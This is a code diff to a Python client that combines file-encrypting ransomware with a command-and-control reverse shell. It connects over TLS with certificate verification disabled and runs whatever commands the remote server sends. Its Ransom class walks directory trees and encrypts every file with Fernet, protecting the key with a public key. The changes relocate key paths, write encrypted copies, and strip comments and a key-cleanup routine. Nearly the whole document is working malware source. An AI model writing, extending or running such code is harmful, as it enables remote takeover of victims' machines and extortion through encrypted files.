@@ -12,16 +12,14 @@ from cryptography.hazmat.primitives.asymmetric import padding
 from cryptography.hazmat.primitives import hashes
 from cryptography.fernet import Fernet
 
-from decrypt import BASE_DIR
-
 SERVER_ADDR = sys.argv[1] if len(sys.argv) > 1 else "127.0.0.1"
 SERVER_PORT = int(sys.argv[2]) if len(sys.argv) > 2 else 5000
 
 BASE_DIR = Path.resolve(Path(__file__)).parent
-PUBLIC_KEY_PATH = BASE_DIR / "certs" / "public.key"
+PUBLIC_KEY_PATH = BASE_DIR / "crypto" / "public.key"
 
-context = ssl.create_default_context(capath="./certs")
-# for self singed
+context = ssl.create_default_context(capath="./crypto")
+
 context.check_hostname = False
 context.verify_mode = ssl.CERT_NONE
 
@@ -54,12 +52,14 @@ class Ransom:
             file.write(self.encrypted_symmetric)
         return f"[*] Key saved to {path_to_save} (in base64: {self.encrypted_symmetric.hex()})\n"
 
-    def _encrypt_file(self, file_path: str):
+    def _encrypt_file_with_copy(self, file_path: str):
         try:
             with open(file_path, "rb") as file:
                 data = file.read()
                 encrypted_data = self.fernet.encrypt(data)
-            with open(file_path, "wb") as file:
+
+            encrypted_copy = f"{file_path}.encrypted"
+            with open(encrypted_copy, "wb") as file:
                 file.write(encrypted_data)
             return f"[*] {file_path} encrypted successfully"
         except Exception as e:
@@ -68,20 +68,15 @@ class Ransom:
     def encrypt(self, path):
         result = ""
         if os.path.isfile(path):
-            result += self._encrypt_file(path)
+            result += self._encrypt_file_with_copy(path)
         elif os.path.isdir(path):
             for root, dirs, files in os.walk(path):
                 for file in files:
                     full_path = os.path.join(root, file)
-                    result += self._encrypt_file(full_path)
+                    result += self._encrypt_file_with_copy(full_path)
         else:
             result = f"[!] Path not found: {path}"
         return result
-
-    def cleanup(self):
-        # cleanup keys in memory
-        self.symmetric = Fernet.generate_key()
-        self.fernet = Fernet(self.symmetric)
 
 
 def run_client():
@@ -93,16 +88,11 @@ def run_client():
             print("[*] Connected to server")
 
             while True:
-                # send prompt
-                prompt = f"{os.getlogin()}:{os.getcwd()}> "
-                # secure_client.send(prompt.encode())
-
                 cmd = secure_client.recv(4096).decode("utf-8").strip()
 
                 if not cmd:
                     continue
 
-                # exit if cmd is 'quit'
                 if cmd == "quit":
                     break
 
@@ -121,7 +111,6 @@ def run_client():
                     secure_client.send(response.encode())
                     continue
 
-                # cd with os.chdir
                 if cmd.startswith("cd"):
                     try:
                         os.chdir(cmd[3:])
@@ -130,7 +119,6 @@ def run_client():
                         secure_client.send(f"[!] Error change dir: {e}".encode())
                     continue
 
-                # execution other commands
                 try:
                     cmd_args = shlex.split(cmd)
                     proc = subprocess.Popen(
@@ -148,7 +136,6 @@ def run_client():
                 except Exception as e:
                     secure_client.send(f"{e}\n\r".encode("utf-8"))
 
-            # closing connection
             secure_client.send("[*] Connection closed\n\r".encode("utf-8"))
 
 
